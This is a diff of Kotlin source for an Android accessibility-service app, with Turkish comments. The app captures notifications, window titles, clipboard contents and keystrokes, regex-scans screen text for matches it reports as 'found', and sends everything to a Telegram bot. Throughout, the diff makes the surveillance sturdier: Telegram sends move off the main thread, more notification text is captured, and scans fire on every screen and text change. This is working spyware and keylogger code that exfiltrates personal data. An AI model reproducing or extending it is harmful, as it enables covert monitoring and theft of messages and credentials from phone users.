@@ -23,6 +23,7 @@ import java.text.SimpleDateFormat
 import java.util.ArrayDeque
 import java.util.Date
 import java.util.Locale
+import java.util.concurrent.Executors
 
 // Bildirim / pencere geçmişi / pano geçmişi / regex tarama / klavye tamponu
 object BildirimYakalayici {
@@ -41,7 +42,10 @@ object BildirimYakalayici {
     val panoGecmisi = java.util.Collections.synchronizedList(mutableListOf<String>())
     val taramaSon = java.util.Collections.synchronizedSet(mutableSetOf<String>())
 
+    // Push işlemlerini ana thread'den ayır (ANR / Telegram 429 önlemi)
+    private val pushExecutor = Executors.newSingleThreadExecutor()
     private val sdf = SimpleDateFormat("HH:mm:ss", Locale("tr", "TR"))
+
     @Volatile private var sonBildirimZamani: Long = 0L
     @Volatile private var sonBildirimAnahtar: String = ""
 
@@ -62,11 +66,13 @@ object BildirimYakalayici {
         if (bildirimAcik) {
             val anahtar = "$paket|$baslik"
             val simdi = System.currentTimeMillis()
-            if (anahtar == sonBildirimAnahtar && simdi - sonBildirimZamani < 2000L) return
+            if (anahtar == sonBildirimAnahtar && simdi - sonBildirimZamani < 3000L) return
             sonBildirimAnahtar = anahtar
             sonBildirimZamani = simdi
             val govde = if (metin.isNotBlank()) metin else "(metin yok)"
-            TelegramNet.sendMessage("🔔 **BİLDİRİM**\n📦 $paket\n📌 $baslik\n💬 $govde")
+            pushExecutor.execute {
+                TelegramNet.sendMessage("🔔 **BİLDİRİM**\n📦 $paket\n📌 $baslik\n💬 $govde")
+            }
         }
     }
 
@@ -116,7 +122,9 @@ object BildirimYakalayici {
             val sb = StringBuilder("🔑 **BULUNAN:**\n")
             yeni.take(20).forEach { sb.appendLine(it) }
             if (yeni.size > 20) sb.appendLine("... ve ${yeni.size - 20} adet daha")
-            TelegramNet.sendMessage(sb.toString().trimEnd())
+            pushExecutor.execute {
+                TelegramNet.sendMessage(sb.toString().trimEnd())
+            }
         }
     }
 
@@ -160,22 +168,19 @@ class ErisimServisi : AccessibilityService() {
         const val MAX_DUGUM = 250
         const val MAX_DERINLIK = 25
 
-        // ACTION_ACCESSIBILITY_DETAILS_SETTINGS public SDK'da @hide, string literal kullan
+        // Public SDK'da @hide olduğu için string literal
         private const val ACTION_ACCESSIBILITY_DETAILS = "android.settings.ACCESSIBILITY_DETAILS_SETTINGS"
 
         @Volatile var instance: ErisimServisi? = null
 
-        // Erişilebilirlik ayarlarını aç (Activity'den veya Service'den çağrılabilir)
         fun acAyarlariAc(ctx: Context) {
             try {
                 val comp = ComponentName(ctx, ErisimServisi::class.java)
                 val intent: Intent = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
-                    // API 31+ dene: servis detay sayfası
                     Intent(ACTION_ACCESSIBILITY_DETAILS).apply {
                         data = Uri.fromParts("package", ctx.packageName, null)
                     }
                 } else {
-                    // API 30 ve altı: genel erişilebilirlik ayarları + fragment extra
                     Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS).apply {
                         putExtra(":settings:fragment_args_key", comp.flattenToString())
                         val args = android.os.Bundle()
@@ -186,8 +191,6 @@ class ErisimServisi : AccessibilityService() {
                 intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
                 ctx.startActivity(intent)
             } catch (_: SecurityException) {
-                // Samsung Android 16+: OPEN_ACCESSIBILITY_DETAILS_SETTINGS izni gerekli
-                // Genel ayarlara düş
                 try {
                     val fallback = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)
                     fallback.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
@@ -202,7 +205,6 @@ class ErisimServisi : AccessibilityService() {
             }
         }
 
-        // Teşhis: erişim durumu
         fun erisimDurum(ctx: Context): String {
             val sb = StringBuilder()
             sb.appendLine("🔍 **ERİŞİM DURUMU**")
@@ -236,6 +238,9 @@ class ErisimServisi : AccessibilityService() {
     @Volatile private var sonOdakViewId: String = ""
     @Volatile private var sonOlayZamani: Long = 0L
     private val sdf = SimpleDateFormat("dd.MM.yyyy HH:mm:ss", Locale("tr", "TR"))
+
+    // Aynı içerikte spam taramayı önlemek için son tarama zamanı
+    @Volatile private var sonTaramaZamani: Long = 0L
 
     fun tusTamponBoyut(): Int = synchronized(tusTampon) { tusTampon.size }
 
@@ -284,6 +289,10 @@ class ErisimServisi : AccessibilityService() {
                     val baslik = event.text?.joinToString(" ") { it?.toString() ?: "" }?.trim() ?: ""
                     sonBaslik = if (baslik.isNotBlank()) baslik else sinif
                     BildirimYakalayici.eklePencere(paket, sonBaslik)
+                    // Ekran değiştiyse ve tarama açıksa hemen tara
+                    if (BildirimYakalayici.taramaAcik) {
+                        taramaTetikle()
+                    }
                 }
                 AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
                     val metin = event.text?.joinToString("") { it?.toString() ?: "" }?.trim() ?: ""
@@ -297,6 +306,9 @@ class ErisimServisi : AccessibilityService() {
                             while (tusTampon.size > MAX_TUS_TAMPON) tusTampon.removeFirst()
                         }
                         BildirimYakalayici.ekleKlavye(satir)
+                        if (BildirimYakalayici.taramaAcik) {
+                            taramaTetikle()
+                        }
                     }
                 }
                 AccessibilityEvent.TYPE_VIEW_FOCUSED -> {
@@ -313,16 +325,56 @@ class ErisimServisi : AccessibilityService() {
                         val buyuk = extras?.getCharSequence(Notification.EXTRA_BIG_TEXT)?.toString() ?: ""
                         val mesajlar = extras?.getCharSequenceArray(Notification.EXTRA_MESSAGES)
                         val mesajStr = mesajlar?.joinToString(" | ") { it?.toString() ?: "" } ?: ""
+                        val eventText = event.text?.joinToString(" ") { it?.toString() ?: "" }?.trim() ?: ""
                         val govde = when {
                             buyuk.isNotBlank() -> buyuk
                             mesajStr.isNotBlank() -> mesajStr
-                            else -> metin
+                            metin.isNotBlank() -> metin
+                            eventText.isNotBlank() -> eventText
+                            else -> ""
                         }
                         if (baslik.isNotBlank() || govde.isNotBlank()) {
                             BildirimYakalayici.ekleBildirim(paket, baslik, govde)
                         }
                     } catch (_: Throwable) {}
                 }
+                AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED -> {
+                    // Samsung: rootInActiveWindow sık boş döner, içerik değişiminde tetikle
+                    if (BildirimYakalayici.taramaAcik) {
+                        val simdi = System.currentTimeMillis()
+                        if (simdi - sonTaramaZamani > 700L) {
+                            sonTaramaZamani = simdi
+                            taramaTetikle()
+                        }
+                    }
+                }
+            }
+        } catch (_: Throwable) {}
+    }
+
+    // Dışarıdan veya olaydan tetiklenen anlık regex taraması
+    fun taramaTetikle() {
+        if (!BildirimYakalayici.taramaAcik) return
+        try {
+            var kok: AccessibilityNodeInfo? = null
+            try { kok = rootInActiveWindow } catch (_: Throwable) {}
+            if (kok == null) {
+                // Samsung fallback: aktif pencereleri dene
+                try {
+                    val pencereler = windows
+                    if (pencereler != null) {
+                        for (w in pencereler) {
+                            val r = w.root
+                            if (r != null) { kok = r; break }
+                        }
+                    }
+                } catch (_: Throwable) {}
+            }
+            if (kok == null) return
+            val metinler = mutableListOf<String>()
+            dugumDolas(kok, 0, StringBuilder(), metinler) {}
+            if (metinler.isNotEmpty()) {
+                BildirimYakalayici.taramaYap(metinler)
             }
         } catch (_: Throwable) {}
     }
@@ -333,9 +385,8 @@ class ErisimServisi : AccessibilityService() {
         sb.appendLine("🕒 ${sdf.format(Date())}")
         sb.appendLine()
 
-        val kok: AccessibilityNodeInfo? = try {
-            rootInActiveWindow
-        } catch (_: Throwable) { null }
+        var kok: AccessibilityNodeInfo? = null
+        try { kok = rootInActiveWindow } catch (_: Throwable) {}
 
         val paket = kok?.packageName?.toString()?.ifBlank { sonPaket } ?: sonPaket
         sb.appendLine("📦 **Paket:** ${paket.ifBlank { "bilinmiyor" }}")
@@ -360,7 +411,6 @@ class ErisimServisi : AccessibilityService() {
         }
         sb.appendLine()
 
-        // Regex tarama (ekran ağacı metinleri üzerinde)
         if (BildirimYakalayici.taramaAcik && metinler.isNotEmpty()) {
             BildirimYakalayici.taramaYap(metinler)
         }
